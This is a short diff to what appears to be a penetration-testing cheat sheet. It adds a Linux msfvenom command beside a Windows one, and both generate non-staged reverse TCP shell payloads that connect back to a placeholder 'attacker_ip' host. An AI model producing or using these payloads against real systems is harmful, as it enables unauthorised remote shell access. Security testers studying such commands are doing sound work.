@@ -30,7 +30,8 @@ For Linux
 * linux/x86/shell/reverse_tcp
 
 ### 1.1 Partial payload
-* `msfvenom -p windows/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
+* WIndows: `msfvenom -p windows/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
+* Linux: `msfvenom -p linux/x86/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
 * -f python,c...
 
 ### 1.2 Executable output
